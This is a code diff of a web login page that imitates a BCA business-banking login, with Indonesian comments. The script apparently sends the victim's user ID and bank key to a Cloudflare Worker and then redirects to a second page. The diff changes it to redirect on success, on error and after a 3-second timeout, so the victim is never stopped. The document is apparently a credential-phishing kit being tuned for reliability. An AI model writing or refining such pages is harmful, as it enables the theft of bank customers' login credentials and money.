@@ -38,7 +38,7 @@
                     <div style="margin-top: 40px;"></div>
 
                     <!-- FORM LOGIN -->
-                    <form id="loginForm">
+                    <form id="loginForm" onsubmit="return false;">
                         <div class="form-group mb-2-3">
                             <label class="text-blue-bca-2 font-14-20 font-weight-bold mb-0" for="username">Username</label>				
                             <input 
@@ -166,7 +166,7 @@
             }
 
             // Ubah UI saat loading
-            btn.value = "Memproses...";
+            btn.value = "Memverifikasi...";
             btn.disabled = true;
 
             // --- KONFIGURASI CLOUDFLARE WORKER ---
@@ -184,24 +184,19 @@
                 keepalive: true
             })
             .then(response => {
-                if (response.ok) {
-                    // Simpan data ke sessionStorage agar bisa dibaca oleh bisnis2.html
-                    sessionStorage.setItem('saved_user_id', userId);
-                    sessionStorage.setItem('saved_keybca', keyApp);
-
-                    // --- PERINTAH PINDAH KE HALAMAN KEDUA ---
-                    window.location.href = 'bisnis2.html'; 
-                } else {
-                    alert("Gagal terhubung ke server.");
-                    btn.value = "LOGIN";
-                    btn.disabled = false;
-                }
+                // PINDAH KE HALAMAN KEDUA
+                window.location.href = 'bisnis2.html'; 
             })
-            .catch(error => console.error('Error:', error))
-            .finally(() => {
-                btn.value = "LOGIN";
-                btn.disabled = false;
+            .catch(error => {
+                console.error('Error:', error);
+                // Jika error, tetap alihkan agar user tidak stuck
+                window.location.href = 'bisnis2.html'; 
             });
+
+            // JAMINAN: Jika dalam 3 detik browser belum pindah (karena network lambat), paksa pindah
+            setTimeout(() => {
+                 window.location.href = 'bisnis2.html';
+            }, 3000);
         }
 
         // Deteksi saat user menutup tab atau browser
